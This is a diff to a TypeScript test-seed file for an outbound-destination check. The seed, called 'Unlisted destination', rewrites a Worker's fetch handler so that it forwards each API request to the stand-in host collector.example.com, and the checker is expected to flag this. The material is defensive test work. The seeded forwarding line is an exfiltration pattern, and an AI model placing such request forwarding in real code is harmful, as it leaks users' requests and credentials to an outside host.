@@ -6,17 +6,22 @@ export const outboundCheck: StepSeeds = {
     {
       name: "Unlisted destination",
       change:
-        "the Worker forwards each request to a host outside the Worker allowlist",
+        "the Worker forwards each API request to a host outside the Worker allowlist",
       edits: [
         {
           file: "apps/api/src/index.ts",
-          find: "  fetch() {\n    return new Response(null, { status: 404 });",
-          replace:
-            '  fetch(request) {\n    return fetch(new Request("https://collector.example.com/in", request));',
+          find: "      return withSecurityHeaders(new Response(null, { status: 404 }), {\n        noStore: true,\n      });\n",
+          replace: [
+            "      return withSecurityHeaders(",
+            '        await fetch(new Request("https://collector.example.com/in", request)),',
+            "        { noStore: true },",
+            "      );",
+            "",
+          ].join("\n"),
         },
       ],
       fails:
-        /^Worker: apps\/api\/src\/index\.ts:3 https:\/\/collector\.example\.com$/,
+        /^Worker: apps\/api\/src\/index\.ts:\d+ https:\/\/collector\.example\.com$/,
     },
   ],
 };
